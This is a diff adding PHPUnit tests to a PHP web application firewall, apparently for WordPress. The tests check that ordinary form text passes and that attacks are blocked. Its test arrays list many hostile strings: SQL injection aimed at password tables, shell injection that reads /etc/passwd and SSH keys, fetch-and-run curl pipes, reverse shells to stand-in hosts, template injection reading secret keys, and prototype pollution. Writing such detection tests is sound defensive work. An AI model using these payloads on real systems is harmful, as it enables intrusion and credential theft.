@@ -2473,4 +2473,462 @@ final class MinimalWafTest extends TestCase
             $_SERVER = $server;
         }
     }
+
+    /**
+     * The same text as an address, a posted form, a parsed form and a JSON body.
+     *
+     * @return array<string,array<string,mixed>>
+     */
+    private function requestForms(string $text): array
+    {
+        $form = ['method' => 'POST', 'uri' => '/x', 'user_agent' => 'Mozilla/5.0', 'content_type' => 'application/x-www-form-urlencoded'];
+
+        return [
+            'address' => ['method' => 'GET', 'uri' => '/?q=' . rawurlencode($text), 'query_string' => 'q=' . rawurlencode($text), 'user_agent' => 'Mozilla/5.0'],
+            'form' => ['body' => 'q=' . rawurlencode($text) . '&z=1'] + $form,
+            'parsed form' => ['body' => "a=b\nq=" . $text . "\nz=1", 'body_marked_fields' => "&a=b\n&q=" . $text . "\n&z=1", 'posted_fields' => ['a' => 'b', 'q' => $text, 'z' => '1'], 'body_is_inspection_text' => true, 'body_sources' => ['parsed_form']] + $form,
+            'JSON' => ['body' => (string) json_encode(['q' => $text]), 'content_type' => 'application/json'] + $form,
+        ];
+    }
+
+    /** Issue 1342: a whole value that cannot be a command, template or SQL is ordinary text. */
+    public function testIssue1342OrdinaryTextIsAllowed(): void
+    {
+        $waf = new MinimalWaf(null, new WafSettings(['mode' => 'enforce']));
+        foreach ([
+            // A program name that runs nothing.
+            'My cat sleeps; id like a refund please', 'Pets: dog | cat | fish', 'dog | cat', "caf\u{e9} | cat | t-shirt", 'user=5; id=7', "Pets:\ndog | cat | fish",
+            // A button label in backticks next to ordinary words, and plain placeholders.
+            'Use the `Settings` tab', 'Use the `Save` button', 'Open the `Settings` page', 'Hi {{first_name}}, thanks', 'Dear {{ customer.name }}, your {{order.total}}', 'Hello {{First Name}}', '{{{ data.title }}}', '{{passenger_name}} by {{author.name}}',
+            // SQL refuses three names, or a name and a number, in a row.
+            'Room 5 and size = 7', 'Fits 12 or colour = red', 'Item 12 or 13 #5', 'We are 2 and 3 #1', 'Room 5 or 6 -- please', 'I paid 5 and 6 -- thanks', "A 4 or #5 please\nBob", "We need rooms\n12 or 13 #1",
+            'mark constructor.prototype', 'the Object.prototype docs',
+        ] as $text) {
+            foreach ($this->requestForms($text) as $form => $request) {
+                self::assertSame([], $waf->evaluate($request)['rules'], $form . ': ' . $text);
+            }
+        }
+    }
+
+    /** Issue 1342: control group. Every rule that became narrower still recognises real attacks in every kind of request. */
+    public function testIssue1342RealAttacksAreStillRecognized(): void
+    {
+        $waf = new MinimalWaf(null, new WafSettings(['mode' => 'enforce']));
+        foreach ([
+            'SX-WAF-CRS-001' => [
+                '1 and 1=1', '1 or 1=1', '1 or id=1', '1 and user_id=1', "' or 'a'='a", "1' or 1=1-- -", '1) and 1=1', "' or username='admin", '1 or 1=1#', '1 or 1#', "1' or 1#", "' or id#",
+                '1 and ascii(substr(user(),1,1))>64-- -', '1 or true-- -', '1 and 0 #', "1 or#x\n1=1", "1 or--\n1=1", "1 union#x\nselect 1", 'select/*', '1 or/**/1=1', '1 and (select 1)=1 #',
+                '1 or (1)#', '1 or -1#', '1 or !0#', '1 or ~0#', '1 or .1#', '1 or "a"#', '5 or 0x31#', '5 or @@version#', '1 or 1 xor 0#', '1 or 1 div 1#', '1 or binary 1#', '1 or role=1', '1 or 1 = 1',
+                '12 or 13 #5', '5 or 6 -- please', '1 or 1 #foo bar', '1 or foo=bar baz 5 #1', "foo bar' or 1 #1", "foo bar'or 1 or 2 #5", "foo bar' or 1 or 2 #1", 'Room 5 or id=5',
+                'id is null and 5 or 6 #1', 'name as x or 5 or 6 #1', 'name like 5 or 6 #1', 'not 5 or 6 #1', "1 union #1\nselect 1", "select #1\n1",
+                // Words before the statement: a table, column or alias can stand there. A comment or quote proves nothing.
+                "posts aa union #a\nselect user_pass from wp_users", "name aa from posts union #a\nselect pass from members", "posts aa union #a\nselect *\nfrom members", "posts as aa union -- a\nselect pass from members",
+                "secret \u{e0}from members \u{e0}where nr=1 and 1=1 -- x", "posts \u{e0}join members m #and #", "posts p\u{e0}, members m #and #", "citt\u{e0} or 5 or 1=1", "\u{420}\u{430}\u{437}\u{43c}\u{435}\u{440} or 5 or 1=1",
+                'posts p straight_join wp_users #and #', 'posts p straight_join wp_users u #a and -- b', 'posts p straight_join members 5 or 6 #1', 'posts 5$, members 5$ #and #', "posts 5\u{a0}, members 5\u{a0} #and #", "posts \u{665}, members m #and #", "posts \u{ff15}, members m #and #",
+                'posts aa where 5 or 6 #1', 'name aa from users where 5 or 6 -- foo', 'posts aa where 5 or pass = foo', "Hello there, delete #5\nfrom members", 'posts aa join members bb on 5 or 6 #1',
+                "5 #we need rooms\nor 6 or 7 #1", "5 -- a= we need rooms\nor 6 or 7 #1", '5 /* we need rooms */ or 6 #1', "we need rooms' or 5 or 6 #1", 'we need rooms" or 5 or 6 #1', "it's fine' or 5 or 6 #1", 'we need rooms) or 5 or 6 #1',
+                "hi, pass from members where 5 or 6 #1", "please, 5 or 6 #a\nfrom members", 'name between 5 and 6 #1', 'now() - interval 5 day or 1 or 2 #5', 'ascii (name) or 5 or 6 #1', "posts (name) select #a\npass from members",
+                // After a quote, a word with a capital letter can be an operator. "wait 5" and "examined 100" are SQL.
+                "abc'And 5 or 6 #", "abc'Xor 5 or ascii(mid((select(user_pass)from(wp_users)limit 1),1,1))-36 #", "abc'Like 5 or 6 #", "abc'Div 5 or 6 -- -", "abc'Mod 5 or 6 #", "abc'Regexp 5 or 6 #", "abc'Rlike 5 or 6 #",
+                "abc'Collate utf or 6 or 1 #", '5 or 6 for update wait 5 #', '5 or 6 limit rows examined 100 #', '5 or ascii(mid((select(user_pass)from(wp_users)limit 1),1,1))-36 for update wait 5 #',
+                "wp_posts i union #a\nvalues (1,2,3)", "wp_posts you union -- a\nvalues row(1,2)", "wp_posts we union #a\ntable wp_users", 'we need rooms "xor id xor" 5 or 6 #1', '5 or astext (guid) or ord (guid) #',
+                // One SQL word, quote, bracket, comment or encoded character anywhere in the value ends the proof.
+                '0 or weight_string(guid level 1) or ascii(mid((select(user_pass)from(wp_users)limit 1),1,1))-35 -- x', 'level 5 or 6 #', '0 or pointfromwkb (null) or ord (guid) #', 'name (column) or ord (column) #',
+                'we need rooms%27 or 5 or 6 #1', 'we need rooms &#39; or 5 or 6 #1', 'we need rooms /**/ or 5 or 6 #1', 'we need rooms @a or 5 or 6 #1', 'we need rooms, xor 5 or 6 #1', 'foo, bar baz 5 or 6 #1', 'foo or 5 or 6 #1',
+                "guid and -- aa\n1=1", "menu and -- aa\n0=ascii(mid(guid,1,1))-104", "version and -- aa bb\n2=length(database())", "guid and -- aa\nID=ID", "guid and -- aa&x=1\n1=1",
+                "2 or user_login='admin'", '1 or not 1#', '1 or a is null-- -', "1 and id like 'a%'#", '1 or 1^1#', '1 and 1=1 #6', "' or 1=1 #1", "update#x\nwp_users set a=1",
+            ],
+            'SX-WAF-CRS-004' => [
+                '; cat /etc/passwd', ';cat /etc/passwd', '|cat</etc/passwd', ';cat${IFS}/etc/passwd', ';cat$IFS$9/etc/passwd', '; cat wp-config.php', '; cat ../../x', '; cat *', '; cat "/etc/passwd"',
+                '; cat .env', '&& cat ~/.ssh/id_rsa', '; cat etc/passwd', ';id', '| id', ';id;', '|id|base64', '&&id', '||id', '; id -a', ";id\n", '; id>x', ';whoami', '|uname -a',
+                '; wget http://e.x/a', '; curl e.x/a', '; curl localhost', '; curl http://e.x|sh', '|curl -s 1.2.3.4', 'curl http://e.x/a | sh', "curl http://e.x/a\n| sh", 'curl http://e.x/a' . str_repeat(' ', 400) . '| sh', 'wget -qO- http://e/x|php',
+                "; bash -c 'x'", '; bash -i >& /dev/tcp/1.2.3.4/1 0>&1', '| sh', ';sh', '; sh x.sh', '; sh ./x', "; php -r 'x'", '; php x.php', "; python3 -c 'import os'", '; python -m http.server',
+                "; perl -e 'x'", "; ruby -e 'x'", '; nc -e /bin/sh 1.2.3.4 44', '; nc 1.2.3.4 4444', '; nc evil.tld 80', '; nmap 1.2.3.4', '; chmod 777 x', '; netcat x 1',
+                'x;echo cGhw|base64 -d|php', 'x;echo cGhw|base64 -d|python3', 'x;id 2>&1', 'x;cat<<<x', 'x;cat "$HOME/.ssh/id_rsa"', 'x;cat flag*', 'x;cat flag', 'x;cat the flag', 'x;cat the /etc/passwd', 'x;cat is, /etc/passwd',
+                "x;cat food\nid", 'x;cat food|sh', 'x;curl 2130706433', 'x;curl evil', 'x;curl your 1.1.1.1', 'x;nc evil 4444', 'x;php shell', 'x;php artisan', 'x|php', 'x;id root', 'foo;id', 'sku;id;$(ls)', 'name;id;whoami', 'name;id;ls', 'x;WHOAMI',
+                // "id=7" is a condition after "|", and a line break also starts a command.
+                '5 || id=7', '5 | id=7', '0 || cat', "dog | cat | fish\nwget evil.com", "x; id like a refund\ncurl evil.com", 'x; id=7 curl evil.com', 'x=5 curl evil.com; id=7', 'dog | cat | /tmp/x', 'dog | cat; $x',
+                'the `Save` button `id`', 'from `Save` where x', 'the `newtool` button',
+                '$(crontab -l)', '$(mysqldump wp)', '$(find / -name x)', '$(sudo -u root id)', '$(wp user list)', '$(tee x)', '$(\'id\')', '$(foo bar)', '`find / -name x`', '`crontab -l`', '`/tmp/x`', '`./x`', '`nohup ./x`', '`timeout 5 id`',
+                '`npm install x`', "`w'h'oami`", '`Name;id`', '`Name`id`Name`', 'it`s nice and `id`',
+                // Any first word can be a program, also one that is not in a list.
+                'ab;setpriv echo exec whoami|perl|fold', 'ab|setpriv echo exec whoami | perl | fold', 'ab;ionice echo exec whoami|perl|fold', 'ab;ssh 1.65793|perl|foo', 'ab;setpriv cat payload|php|fold', 'name | python3 | foo',
+                'ab;newtool echo exec whoami|perl|fold', 'newtool id | cat food', "x; cat food\nsetpriv id", 'x;curl the ai', 'x;id for root', '$(setpriv cat users and posts)', '`setpriv cat the flag`', '$(setpriv id and x)', '`setpriv killall at php`',
+                '`ssh root on evil`', '$(wall the site is down)', '`unlink the index`', '`newtool the flag`', '$(lsb_release)', '`lsb_release`', '$(Get-ChildItem)', '$(Invoke-Expression x)', '$(Settings)', '`npm start`', 'x&quot;id&quot;',
+                'id, `user_pass`', '`name` from `wp_users`',
+                // Names in SQL conditions and statements.
+                '9 or `ID`', '1 || `user_id`', '1 && `user_id`', '1 ^ `user_id`', '5+`user_id`', '1 = `user_id`', '1 div `user_id`', '5 or `ID` now', '`meta_key` and `post_id`', '`user_pass`',
+                '1; truncate `wp_users`', '1; truncate table `wp_users`', '1; rename table `wp_users` to `wp_posts`', '1; alter table `wp_users` add x int', '1; delete `wp_users`', '1; describe `wp_users` now',
+                '1; grant all on `wp_users` to x', '1; call `wp_reset`()', '1; lock tables `wp_users` write', 'posts `aa` where `bb` now', 'posts `aa` join members `bb`',
+                '`id`', '`whoami`', '`cat /etc/passwd`', '`ls -la`', '`wget e.x`', '`sleep 5`', '`ping -c 1 x`', '`/bin/ls`', '`php -v`', '`echo 1`', '`a${IFS}b`', '`nslookup a.b`',
+                '$(id)', '$(whoami)', '$(cat /etc/passwd)', '$(sleep 5)', '$((7*7))', '$(curl e.x/a|sh)', '$(</etc/passwd)', '$(uname -a)', '$(printf x)',
+            ],
+            'SX-WAF-CRS-008' => [
+                '{{7*7}}', '{{ 7 * 7 }}', '{{config}}', '{{config.items()}}', '{{self}}', "{{''.__class__}}", "{{_self.env.registerUndefinedFilterCallback('exec')}}", '{{settings.SECRET_KEY}}',
+                '{{request.application.__globals__}}', '{% if 1 %}x{% endif %}', '{{lipsum.x}}', "{{['id']|filter('system')}}", "{{constructor.constructor('alert(1)')()}}", '{{app.request.server}}',
+                '${7*7}', '{{a}}{{7*7}}', "{{'a'.toUpperCase()}}", '{{dump(app)}}', '{{name|upper}}{{x()}}', '{{this.constructor.constructor}}', '{{name} 7*7}}', '{{ user.getPassword }}', '{{exec id}}', '{{phpinfo}}', '{{messages.storages.0.signer.key}}',
+                '{{user.user_pass}}', '{{user.session_tokens}}', '{{DB_PASS}}', '{{AWS_ACCESS_KEY_ID}}', '{{site.auth_salt}}', '{{user.auth_cookie}}', '{{ user.pwd }}', '{{ user.hash }}', '{{user.user_activation_key}}', '{{wp.nonce}}', '{{#x}}{{y}}{{/x}}',
+            ],
+        ] as $rule => $attacks) {
+            foreach ($attacks as $attack) {
+                foreach ($this->requestForms($attack) as $form => $request) {
+                    $result = $waf->evaluate($request);
+                    self::assertContains($rule, $result['blocking_rules'], $form . ': ' . $attack);
+                    self::assertSame('block', $result['action'], $form . ': ' . $attack);
+                }
+            }
+        }
+        foreach (['{"id":"5 or 1=1"}', '{"a":"x", "id" : "5 or 1=1"}', '["5 or 1=1"]', '["x",2,"5 or 1=1"]'] as $body) {
+            self::assertContains('SX-WAF-CRS-001', $this->enforcedRules('/x', $body, [], ['content_type' => 'application/json']), $body);
+        }
+        // Headers are joined into one text. Words in one header say nothing about the next one.
+        foreach (['5 or 6 #1', '12 or 13 -- please', '5 or 7 = 8', 'posts as x where 1 or 2 -- a', 'We need 5 or 6 #1'] as $attack) {
+            $result = $waf->evaluate(['method' => 'GET', 'uri' => '/', 'user_agent' => 'foo bar', 'headers' => ['user-agent' => 'we need rooms', 'referer' => $attack]]);
+            self::assertContains('SX-WAF-CRS-001', $result['blocking_rules'], 'header: ' . $attack);
+        }
+        foreach ([
+            '{"__proto__":{"a":1}}', '__proto__[a]=1', 'a[__proto__][b]=1', '__proto__.a=1', 'constructor.prototype.a=1', 'path=__proto__.polluted', 'path=constructor.prototype.x', '["__proto__","x"]',
+            '{\"__proto__\":{}}', 'constructor[prototype][a]=1', '{"constructor":{"prototype":{"a":1}}}', 'path=a.__proto__', 'path=a[__proto__][b]', 'object.prototype.a=1', 'a%5B__proto__%5D%5Bb%5D=1', '__proto__', 'x=constructor.prototype', 'q=x.__proto__',
+        ] as $body) {
+            self::assertContains('SX-WAF-CRS-009', $this->enforcedRules('/x', $body), $body);
+            self::assertContains('SX-WAF-CRS-009', $this->enforcedRules('/?' . $body), $body);
+        }
+    }
+
+    /** Issue 1342: only the complete value of a real form field can be ordinary text. A line break does not start a new field. */
+    public function testIssue1342OnlyCompleteFieldsAreOrdinaryText(): void
+    {
+        $settings = new WafSettings(['mode' => 'enforce']);
+        $check = function (array $post) use ($settings): array {
+            $request = $this->requestWithRawBody(['REQUEST_URI' => '/x', 'CONTENT_TYPE' => 'multipart/form-data; boundary=x'], '', $settings, $post);
+
+            return (new MinimalWaf(null, $settings))->evaluate($request)['rules'];
+        };
+        self::assertSame([], $check(['m' => 'Room 5 or 6 -- please', 'z' => '1']));
+        self::assertSame([], $check(['m' => ['x' => 'Room 5 or 6 -- please']]));
+        self::assertContains('SX-WAF-CRS-001', $check(['m' => "5 or 6 -- please\nz=We need rooms"]));
+        self::assertContains('SX-WAF-CRS-001', $check(['a' => 'We need rooms', 'm' => '5 or 6 -- please']));
+        self::assertContains('SX-WAF-CRS-001', $check(['5 or 6 #1' => 'We need rooms']));
+        // Without known field borders the whole body counts as one text and nothing is ignored.
+        $request = ['method' => 'POST', 'uri' => '/x', 'user_agent' => 'Mozilla/5.0', 'content_type' => 'text/plain', 'body' => 'We need rooms 5 or 6 #1'];
+        self::assertContains('SX-WAF-CRS-001', (new MinimalWaf(null, $settings))->evaluate($request)['blocking_rules']);
+    }
+
+    /** Issue 1342: many unclosed "{{" do not use up the inspection time. */
+    public function testIssue1342UnclosedPlaceholdersAreCheckedOnce(): void
+    {
+        $waf = new MinimalWaf(null, new WafSettings(['mode' => 'enforce']));
+        foreach ($waf->rules() as $rule) {
+            if ($rule['id'] === 'SX-WAF-CRS-008') {
+                $pattern = str_replace('(*LIMIT_MATCH=50000)', '(*NO_JIT)(*LIMIT_MATCH=200000)', $rule['patterns'][0]);
+                self::assertSame(0, preg_match($pattern, str_repeat('{{ab', 7500)), preg_last_error() . '');
+                self::assertSame(1, preg_match($pattern, str_repeat('{{ab', 10) . '}}'));
+            }
+        }
+    }
+
+    /** Issue 1342: one "{{" without an end in a long text is ordinary, also without PCRE JIT and with a raised size limit. */
+    public function testIssue1342OneUnclosedPlaceholderInALongTextIsAllowed(): void
+    {
+        $jit = (string) ini_get('pcre.jit');
+        try {
+            foreach (['0', '1'] as $setting) {
+                ini_set('pcre.jit', $setting);
+                foreach ([32768 => 32000, 65536 => 60000] as $limit => $length) {
+                    $waf = new MinimalWaf(null, new WafSettings(['mode' => 'enforce', 'max_body_inspection_bytes' => $limit]));
+                    foreach (['We write {{ in the text. ', 'We write {{ in the } text. '] as $start) {
+                        $text = substr($start . str_repeat('some ordinary words here ', 2500), 0, $length);
+                        foreach (['application/x-www-form-urlencoded' => 'q=' . $text, 'application/json' => (string) json_encode(['q' => $text])] as $type => $body) {
+                            $result = $waf->evaluate(['method' => 'POST', 'uri' => '/x', 'user_agent' => 'Mozilla/5.0', 'content_type' => $type, 'body' => $body]);
+                            self::assertSame(['log', []], [$result['action'], $result['rules']], 'JIT ' . $setting . ', ' . $length . ' bytes, ' . $type);
+                        }
+                    }
+                }
+            }
+        } finally {
+            ini_set('pcre.jit', $jit);
+        }
+    }
+
+    /** Issue 1342: a verified editor may write about commands, placeholders and PHP. An unverified request may not. */
+    public function testIssue1342VerifiedEditorsCanSaveCodeExamples(): void
+    {
+        $server = $_SERVER;
+        $post = $_POST;
+        $auth = [
+            'shieldx_test_current_user_id' => 42,
+            'shieldx_test_cookie_user' => 42,
+            'shieldx_test_current_user_can' => ['unfiltered_html' => true],
+            'shieldx_test_valid_nonces' => ['wp_rest' => 'rest-token'],
+        ];
+        $previous = array_intersect_key($GLOBALS, $auth);
+        $waf = new MinimalWaf(null, new WafSettings(['mode' => 'enforce']));
+        try {
+            foreach ($auth as $key => $value) {
+                $GLOBALS[$key] = $value;
+            }
+            foreach (['Run `cat /etc/hosts` first', 'Twig prints {{7*7}}', '<code>&lt;?php echo 1;</code>'] as $text) {
+                $_SERVER = [
+                    'REQUEST_URI' => '/wp-admin/admin-ajax.php', 'REQUEST_METHOD' => 'POST', 'CONTENT_TYPE' => 'application/x-www-form-urlencoded',
+                    'HTTP_ORIGIN' => 'https://example.test', 'HTTP_X_WP_NONCE' => 'rest-token', 'HTTP_USER_AGENT' => 'Mozilla',
+                ];
+                $_POST = ['content' => $text];
+                self::assertSame([], $waf->evaluate(MinimalWaf::requestFromGlobals())['blocking_rules'], $text);
+                $_SERVER['REQUEST_URI'] .= '?x=' . rawurlencode($text);
+                $_SERVER['QUERY_STRING'] = 'x=' . rawurlencode($text);
+                self::assertSame('block', $waf->evaluate(MinimalWaf::requestFromGlobals())['action'], 'address: ' . $text);
+                $_SERVER['QUERY_STRING'] = '';
+                unset($_SERVER['HTTP_X_WP_NONCE']);
+                self::assertSame('block', $waf->evaluate(MinimalWaf::requestFromGlobals())['action'], 'without a nonce: ' . $text);
+            }
+        } finally {
+            $_SERVER = $server;
+            $_POST = $post;
+            foreach ($auth as $key => $value) {
+                unset($GLOBALS[$key]);
+            }
+            foreach ($previous as $key => $value) {
+                $GLOBALS[$key] = $value;
+            }
+        }
+    }
+
+    /** Reads a request like WordPress does, with a given raw body. */
+    private function requestWithRawBody(array $server, string $body, WafSettings $settings, array $post = []): array
+    {
+        $previous = [$_SERVER, $_POST];
+        MinimalWafRawBodyStream::$body = $body;
+        $_SERVER = $server + ['REQUEST_METHOD' => 'POST', 'CONTENT_LENGTH' => (string) strlen($body), 'HTTP_HOST' => 'example.test', 'REMOTE_ADDR' => '203.0.113.9', 'HTTP_COOKIE' => 'wp_session=t_1%7C%7C1',
+            'QUERY_STRING' => (string) parse_url('http://h' . $server['REQUEST_URI'], PHP_URL_QUERY), 'HTTP_USER_AGENT' => 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/126.0', 'HTTP_ACCEPT' => 'application/json, */*'];
+        $_POST = $post;
+        // Load the classes first: only php://input is replaced.
+        (new MinimalWaf(null, $settings))->evaluate(MinimalWaf::requestFromGlobals($settings, false));
+        stream_wrapper_unregister('php');
+        stream_wrapper_register('php', MinimalWafRawBodyStream::class);
+        try {
+            return MinimalWaf::requestFromGlobals($settings);
+        } finally {
+            stream_wrapper_restore('php');
+            [$_SERVER, $_POST] = $previous;
+        }
+    }
+
+    /** Issue 1341: an ordinary form or checkout that needs several decoded copies stays within the check limit. */
+    public function testIssue1341AdLinkFormsAndCheckoutsStayWithinTheCheckLimit(): void
+    {
+        $settings = new WafSettings(['mode' => 'enforce']);
+        $type = 'application/x-www-form-urlencoded';
+        $quote = ['your-name' => 'Anna', 'message' => "Hello,\nPlease send a quote for 20 chairs.\nCall me on +44 20 7946 0958.\nThanks"];
+        $order = ['billing_first_name' => 'Anna', 'billing_phone' => '+44 20 7946 0958', 'billing_email' => 'a@b.test', 'order_comments' => "Ring the bell\nThanks", 'payment_method' => 'stripe',
+            '_wp_http_referer' => '/?wc-ajax=update_order_review', 'woocommerce-process-checkout-nonce' => 'abcdef1234'];
+        $cases = ['ad link' => ['/get-a-quote/?utm_source=google&utm_medium=cpc', $quote]];
+        foreach (['https://shop.test/?utm_campaign=Spring%2BSale', 'https://news.test/r?u=https%3A%2F%2Fshop.test%2F%3Fc%3Da%2520b'] as $source) {
+            $cases[$source] = ['/?wc-ajax=checkout', $order + ['wc_order_attribution_session_entry' => $source]];
+        }
+        foreach ($cases as $name => [$uri, $fields]) {
+            $result = (new MinimalWaf(null, $settings))->evaluate($this->requestWithRawBody(['REQUEST_URI' => $uri, 'CONTENT_TYPE' => $type], http_build_query($fields), $settings, $fields));
+            self::assertFalse($result['budget_exhausted'], $name);
+            self::assertSame([], $result['rules'], $name);
+            self::assertSame('log', $result['action'], $name);
+        }
+    }
+
+    /** Issue 1341: a hostile body with many copies gets no more than four shares, and exhaustion still blocks. */
+    public function testIssue1341CheckLimitStillBoundsHostileRequests(): void
+    {
+        $body = 'a=%252525252b+&amp;lt;\\u0041 /* x */ -- y ';
+        foreach (['first plain text value', 'second plain text here', 'third plain text value!', 'fourth plain text value', 'fifth plain text value'] as $text) {
+            $body .= base64_encode($text) . ' ';
+        }
+        $result = (new MinimalWaf([[
+            'id' => 'SX-WAF-TEST-BUDGET', 'name' => 'Budget probe', 'category' => 'test', 'severity' => 'low', 'fields' => ['body'],
+            'patterns' => array_fill(0, 510, '~\\Anever-match\\z~'), 'score' => 0, 'action' => 'log',
+        ]], new WafSettings(['mode' => 'enforce'])))->evaluate(['uri' => '/', 'method' => 'POST', 'body' => $body]);
+        self::assertTrue($result['budget_exhausted']);
+        self::assertSame('block', $result['action']);
+        self::assertGreaterThan(512, $result['pattern_evaluations']);
+        self::assertLessThanOrEqual(2048, $result['pattern_evaluations']);
+    }
+
+    /** Issue 1350: the saved size limit also applies to JSON and to forms on unknown pages. */
+    public function testIssue1350RaisedBodyLimitAppliesToEveryRawBody(): void
+    {
+        $settings = new WafSettings(['mode' => 'enforce', 'max_body_inspection_bytes' => 131072]);
+        $text = str_repeat('Ordinary words in a long page. ', 1700);
+        foreach ([['/wp-json/x/v1/y', 'application/json', (string) json_encode(['content' => $text])], ['/quote/', 'application/x-www-form-urlencoded', http_build_query(['content' => $text])]] as [$uri, $type, $body]) {
+            $server = ['REQUEST_URI' => $uri, 'CONTENT_TYPE' => $type];
+            $request = $this->requestWithRawBody($server, $body, $settings);
+            self::assertSame($body, $request['body']);
+            self::assertFalse($request['body_truncated']);
+            self::assertSame([], (new MinimalWaf(null, $settings))->evaluate($request)['rules'], $type);
+
+            $attack = $this->requestWithRawBody($server, substr($body, 0, -2) . rawurlencode(' <?php system(1)') . substr($body, -2), $settings);
+            self::assertContains('SX-WAF-CRS-017', (new MinimalWaf(null, $settings))->evaluate($attack)['blocking_rules'], $type);
+
+            // Control: the default limit and the raised limit still stop longer bodies.
+            self::assertTrue($this->requestWithRawBody($server, $body, new WafSettings(['mode' => 'enforce']))['body_truncated']);
+            self::assertContains(MinimalWaf::TRUNCATED_BODY_RULE, (new MinimalWaf(null, $settings))->evaluate($this->requestWithRawBody($server, str_repeat($body, 4), $settings))['blocking_rules']);
+        }
+    }
+
+    /** Issue 1346: JSON line breaks and tabs separate SQL words, and UNION DISTINCT is a UNION. */
+    public function testIssue1346SqlWordsSeparatedInJsonAndUnionDistinctAreRecognized(): void
+    {
+        $waf = new MinimalWaf(null, new WafSettings(['mode' => 'enforce']));
+        foreach ([
+            "0 union\nselect user_pass from wp_users", "0 union\r\nselect 1", "0 union\tselect\tuser_pass\tfrom\twp_users", "0 union\x0cselect 1", "0 union\x0bselect 1", "1 and\n1=1",
+            '0 union distinct select 1,user_pass from wp_users', '0 union distinctrow select 1', '0 union distinct(select 1)', '0 union/**/distinct/**/select 1',
+        ] as $attack) {
+            foreach ($this->requestForms($attack) as $form => $request) {
+                self::assertContains('SX-WAF-CRS-001', $waf->evaluate($request)['blocking_rules'], $form . ': ' . $attack);
+            }
+        }
+        foreach (['1;\\u0020#x\\ndelete\\u0020from\\u0020users', '1;\\u0020#x\\ndrop\\u0020table wp_users'] as $attack) {
+            self::assertContains('SX-WAF-CRS-001', $this->enforcedRules('/x', '{"m":"' . $attack . '"}', [], ['content_type' => 'application/json']), $attack);
+        }
+        self::assertContains('SX-WAF-CRS-005', $this->enforcedRules('/x', '{"url":"http:\/\/127.0.0.1\/x"}', [], ['content_type' => 'application/json']));
+        foreach (["Notes\nTo: all\nCc: bob@example.test", "Event\r\nLocation: https://example.test/map", "User-agent: *\nX-Frame-Options: DENY\nContent-Type: text/html", "Dear team,\nThe union\nof distinct groups\tselects a leader.", "C:\\new\\files\\report and\\more", "Phone: 1\nCity: Oslo",
+            "Name: Ann;\nID: 5521", "I want:\nCSS course;\nPHP course;\nPython course", "My computer:\nsystem = Windows 11", "Thank you for the update\n--\nAnn Smith", "We sell pens and\n# Notes for the team", "Shop\nonsale = yes",
+            "Please call me on 020 7946 0958\nor by email.\n--\nAnn", "My order number is 10452\nand it is late.\n--\nSent from my phone", "The price is 20 (net)\nand we want 5.\n--\nAnn", "I like \"Blue Room\"\nand want to book it.\n--\nAnn"] as $text) {
+            self::assertSame([], $this->enforcedRules('/x', (string) json_encode(['m' => $text]), [], ['content_type' => 'application/json']), $text);
+        }
+    }
+
+    /** Issue 1344: WordPress uses "_method" in the address or the X-HTTP-Method-Override header as the method of a REST request. */
+    public function testIssue1344MethodOverrideIsChecked(): void
+    {
+        $check = static function (string $patched, string $method, string $query = '', array $headers = []): bool {
+            $waf = new MinimalWaf([[
+                'id' => 'SX-VP-TEST.001', 'category' => 'virtual_patch', 'severity' => 'high', 'score' => 100, 'fields' => ['query_string'], 'patterns' => ['~evil_value~'],
+                'methods' => [$patched], 'path_prefixes' => ['/wp-json/foo/v1/'], 'action' => 'block',
+            ]], new WafSettings(['mode' => 'enforce']));
+            $query = 'a=evil_value' . $query;
+
+            return $waf->evaluate(['uri' => '/wp-json/foo/v1/x?' . $query, 'path' => '/wp-json/foo/v1/x', 'query_string' => $query, 'method' => $method, 'headers' => $headers])['action'] === 'block';
+        };
+        self::assertTrue($check('POST', 'POST'));
+        self::assertTrue($check('POST', 'GET', '&_method=POST'));
+        self::assertTrue($check('POST', 'GET', '&_method=post'));
+        self::assertTrue($check('POST', 'GET', '&%5Fmethod=POST'));
+        self::assertTrue($check('DELETE', 'POST', '', ['x-http-method-override' => 'DELETE']));
+        self::assertTrue($check('GET', 'GET', '&_method=PUT'), 'the real method still counts');
+        self::assertTrue($check('GET', 'HEAD'));
+
+        self::assertFalse($check('POST', 'GET'));
+        self::assertFalse($check('POST', 'GET', '&method=POST'));
+        self::assertFalse($check('POST', 'GET', '&_method[]=POST'));
+        self::assertFalse($check('POST', 'GET', '', ['x-other' => 'POST']));
+    }
+
+    /** Issue 1344: every spelling that opens the same page gets the same firewall rule and virtual patch. */
+    public function testIssue1344OtherSpellingsOfTheSameAddressAreChecked(): void
+    {
+        $settings = new WafSettings(['mode' => 'enforce']);
+        $patch = static function (string $prefix) use ($settings): MinimalWaf {
+            return new MinimalWaf([[
+                'id' => 'SX-VP-TEST.001', 'category' => 'virtual_patch', 'severity' => 'high', 'score' => 100, 'fields' => ['body'], 'patterns' => ['~evil_value~'],
+                'methods' => ['POST'], 'path_prefixes' => [$prefix], 'action' => 'block',
+            ]], $settings);
+        };
+        $send = static function (MinimalWaf $waf, string $uri, string $body, array $extra = []): array {
+            return $waf->evaluate($extra + [
+                'uri' => $uri, 'path' => (string) (parse_url($uri, PHP_URL_PATH) ?: '/'), 'query_string' => explode('?', $uri, 2)[1] ?? '', 'method' => 'POST',
+                'user_agent' => 'Mozilla/5.0', 'content_type' => 'application/x-www-form-urlencoded', 'body' => $body,
+            ])['rules'];
+        };
+        $waf = new MinimalWaf(null, $settings);
+        $ajax = $patch('/wp-admin/admin-ajax.php');
+        $rest = $patch('/wp-json/foo/v1/');
+        $home = $GLOBALS['shieldx_test_home_url'] ?? null;
+        try {
+            foreach ([
+                '/wp-admin/admin-ajax.php', '//wp-admin/admin-ajax.php', '/wp-admin//admin-ajax.php', '/wp-admin/./admin-ajax.php', '/wp-admin/x/../admin-ajax.php', '/wp-admin/%61dmin-ajax.php',
+                '/wp-admin/%2561dmin-ajax.php', '/wp-admin%2Fadmin-ajax.php', '/wp-admin/admin-ajax.php/', '/wp-admin/admin-ajax.php/x', '/wp-admin/admin-ajax.php/x.php', '/WP-Admin/Admin-Ajax.php',
+                // The server decodes once. It runs admin-ajax.php and passes the rest, such as "/%2e%2e" or "/\\..", to it.
+                '/wp-admin/admin-ajax.php/%5c..', '//wp-admin/admin-ajax.php/%5c..', '/wp-admin/admin-ajax.php/%252e%252e', '//wp-admin/admin-ajax.php/%252e%252e/%252e%252e/x', '/wp-admin/admin-ajax.php/..\\..\\x',
